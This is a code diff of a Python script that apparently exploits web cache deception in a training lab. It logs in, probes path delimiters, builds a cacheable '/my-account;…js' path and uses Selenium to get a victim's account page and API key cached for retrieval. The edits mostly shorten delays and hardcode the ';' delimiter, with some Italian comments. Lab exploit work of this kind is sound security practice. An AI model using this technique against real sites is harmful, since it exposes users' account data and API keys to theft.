@@ -112,10 +112,10 @@ def print_api_key_div(label, response):
     console.print(f"  {label:<22} Matching API-key <div>: {result}")
     for api_key in api_keys:
         console.print(f"  {'API key':<22} [bold]{escape(api_key)}[/]")
-    if found:
-        time.sleep(10) 
     max_age = get_max_age(response)
     console.print(f"  {'Max Age':<22} {max_age}")
+    if found:
+        time.sleep(1)  # Pause for a second to allow the user to read the output
 
 def print_response_diff(first, second):
     print_step("RESPONSE COMPARISON", "First response versus retry")
@@ -207,7 +207,7 @@ def main():
             retry_on_miss=False,
         )
 
-        time.sleep(2)
+        time.sleep(1)
 
         if response.status_code != 200:
             print_step("STOP", f"Initial request to {base_url}/ returned HTTP {response.status_code}. EXITING...")
@@ -222,7 +222,7 @@ def main():
         )
         console.print(f"  {'Redirect':<22} {response.headers.get('Location', 'none')}")
 
-        time.sleep(2)
+        time.sleep(1)
 
         print_step("LOGIN PAGE", f"GET {base_url}/login")
         login_page = get_with_cache_retry(
@@ -233,7 +233,7 @@ def main():
             retry_on_miss=False,
         )
 
-        time.sleep(2)
+        time.sleep(1)
 
         if login_page.status_code >= 400:
             print_step("LOGIN ERROR", "Could not load the login form.")
@@ -258,7 +258,7 @@ def main():
             allow_redirects=False,
         )
 
-        time.sleep(2)
+        time.sleep(1)
 
         print_step("LOGIN", f"POST {base_url}/login")
         print_status("Login", response)
@@ -278,7 +278,7 @@ def main():
             retry_on_miss=False,
         )
 
-        time.sleep(2)
+        time.sleep(1)
 
         if response.status_code != 200:
             print_step("STOP", f"Account page redirected to {response.headers.get('Location', 'unknown')}.")
@@ -298,7 +298,7 @@ def main():
         )
         print_api_key_div(path_without_extension, response)
 
-        time.sleep(2)
+        time.sleep(1)
 
         if response.status_code != 404:
             print_step("STOP", f"Request to {url_without_extension} returned HTTP {response.status_code}. EXITING...")
@@ -315,7 +315,7 @@ def main():
         )
         print_api_key_div(path_without_extension, response)
 
-        time.sleep(2)
+        time.sleep(1)
 
         if response.status_code != 404:
             print_step("STOP", f"Request to {url_without_extension} returned HTTP {response.status_code}. EXITING...")
@@ -354,7 +354,6 @@ def main():
             )
             print_api_key_div(path_without_extension, response)
 
-            time.sleep(2)
 
             if response.status_code == 200:
                 console.print(" [bold]trovato un delimiter che funziona![/bold]")
@@ -363,6 +362,8 @@ def main():
                 console.print(f"  [bold]Working paths: {working_paths}[/bold]")
                 console.print(f"  [bold]Working delimiters: {working_delimiters}[/bold]")
 
+            time.sleep(1)
+
         console.print(f"\n\n [bold] Discovered working paths: {working_paths}")
         console.print(f"\n [bold] and working delimiters: {working_delimiters}")
 
@@ -370,7 +371,8 @@ def main():
     uuid = str(int(time.time() * 1000))
     random_index = random.randint(0, len(working_delimiters) - 1)
     console.print(f" \n [bold] We are going to use working delimiter: {working_delimiters[random_index]} and path: {working_paths[random_index]}\n")
-    caching_path = "/my-account" + (working_delimiters[random_index] if TEST else ";") + "carlito" + uuid + ".js"
+    # caching_path = "/my-account" + (working_delimiters[random_index] if TEST else ";") + "carlito" + uuid + ".js"
+    caching_path = "/my-account" + ";" + "carlito" + uuid + ".js"       # hardcode the delimiter to ";" a quanto pare l'unico che funziona
     page_to_be_cached = base_url + caching_path
     if start_selenium(2, lab_id=lab_id, uuid=uuid, page_to_be_cached=page_to_be_cached, exploit=True)==1:
         if start_selenium(2, lab_id=lab_id, page_to_be_cached=page_to_be_cached, exploit=False)==1:
